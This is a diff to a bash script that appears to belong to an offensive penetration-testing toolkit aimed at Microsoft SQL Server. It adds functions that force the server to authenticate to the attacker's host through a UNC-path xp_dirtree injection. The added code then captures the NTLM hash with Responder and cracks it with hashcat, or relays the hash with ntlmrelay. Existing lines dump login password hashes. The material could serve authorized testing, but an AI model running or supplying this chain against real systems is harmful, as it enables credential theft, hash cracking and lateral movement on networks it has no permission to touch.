@@ -8,6 +8,7 @@ get_mssql_commands() {
     echo "SELECT TABLE_NAME FROM INFORMATION_SCHEMA.TABLES WHERE TABLE_TYPE = 'BASE TABLE';"
     echo 'Select top 3 * from msdb.dbo.sysusers;'
     echo 'SELECT name, password_hash FROM sys.sql_logins;'
+    echo 'SELECT USER_NAME();'
     get_mssql_injection
     get_mssql_impersonation
     get_mssql_read_files
@@ -542,6 +543,9 @@ get_mssql_read_files() {
 }
 
 get_mssql_unc_path_injection() {
+    if [[ -z "$host_ip" ]]; then
+        host_ip=$(get_host_ip)
+    fi
     unc_path="\\\\$host_ip\\test"
     echo "EXEC master..xp_dirtree \"$unc_path\";"
 }
@@ -682,4 +686,32 @@ get_sql_command_open_query() {
     output_cmd+="SELECT * FROM OPENQUERY(\"$target_server\", '$sql_cmd');"
     echo "$output_cmd"
 
+}
+
+perform_mssql_unc_path_injection() {
+    start_responder
+    local sql_cmd=$(get_mssql_unc_path_injection)
+    echo "sql_cmd: $sql_cmd"
+    run_impacket_mssqlclient "$sql_cmd"
+    if [[ -z $target_account ]]; then
+        echo "No target account found."
+    else
+        get_responder_ntlm "$target_account"
+        if [[ -f "$hash_file" ]]; then
+            hashcat_net_ntlm
+        fi
+    fi
+}
+
+perform_mssql_unc_path_injection_relay() {
+    if [[ -z $mssql_target_ip ]]; then
+        echo "No MSSQL target IP found."
+        return 1
+    fi
+    local original_ip="$target_ip"
+    local target_ip=$mssql_target_ip
+    start_ntlmrelay    
+    local sql_cmd=$(get_mssql_unc_path_injection)
+    target_ip="$original_ip"
+    run_impacket_mssqlclient
 }
